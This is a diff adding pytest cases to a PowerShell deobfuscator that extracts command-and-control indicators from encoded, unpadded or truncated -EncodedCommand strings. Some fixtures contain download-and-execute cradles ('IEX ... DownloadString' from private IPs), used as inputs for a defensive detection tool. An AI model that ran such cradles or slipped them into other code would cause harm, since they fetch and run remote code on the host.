@@ -120,6 +120,51 @@ def test_depth_is_bounded():
     assert len(r.layers) <= 3
 
 
+# ── review findings: evasion-resistant decoding (Codex review of PR #21) ──
+
+
+def test_non_ascii_encoded_command_still_decodes_utf16le():
+    # A valid -EncodedCommand dominated by non-ASCII text has few NUL bytes, so the
+    # NUL-density heuristic must not reroute it to UTF-8 and lose the embedded C2.
+    cmd = "写入日志系统配置更新程序" * 8 + " http://10.1.2.3/a"
+    raw = cmd.encode("utf-16le")
+    assert raw.count(0) < len(raw) * 0.25  # precondition: below the heuristic threshold
+    r = deobfuscate(_ps_encoded(cmd))
+    assert r.decoded
+    assert "10.1.2.3" in r.combined_text
+    assert any("utf-16le" in step for step in r.recipe)
+
+
+def test_unpadded_encoded_command_decodes():
+    # log pipelines routinely strip '=' padding; the complete payload is still recoverable
+    cmd = "IEX (New-Object Net.WebClient).DownloadString('http://10.60.1.7/p1')"
+    b = base64.b64encode(cmd.encode("utf-16le")).decode()
+    unpadded = b.rstrip("=")
+    assert b.endswith("=") and len(unpadded) % 4  # precondition: genuinely unpadded
+    r = deobfuscate(f"powershell -enc {unpadded}")
+    assert r.decoded
+    assert "10.60.1.7" in r.combined_text
+
+
+def test_truncated_encoded_command_recovers_prefix_ioc():
+    # a SIEM-truncated token (length % 4 == 1) still holds the C2 in its complete quartets
+    cmd = "IEX (New-Object Net.WebClient).DownloadString('http://10.70.2.9/x'); Start-Sleep 3600"
+    b = base64.b64encode(cmd.encode("utf-16le")).decode().rstrip("=")
+    trunc = b[: len(b) - (len(b) % 4) - 3]
+    assert len(trunc) % 4 == 1  # precondition: the worst truncation shape
+    r = deobfuscate(f"powershell -enc {trunc}")
+    assert r.decoded
+    assert "10.70.2.9" in r.combined_text
+
+
+def test_random_alnum_token_still_not_decoded():
+    # padding-normalisation must not fabricate layers from a long variable name (len % 4 == 3)
+    token = "ThisIsJustALongCamelCaseFla"
+    assert len(token) % 4 == 3
+    r = deobfuscate(f"Invoke-Thing -Flag {token}")
+    assert not r.decoded
+
+
 def test_chepy_optional_absent_is_graceful(monkeypatch):
     # with chepy unavailable, use_chepy=True must still work via the DIY core only
     import src.clients.common.deobfuscate as d
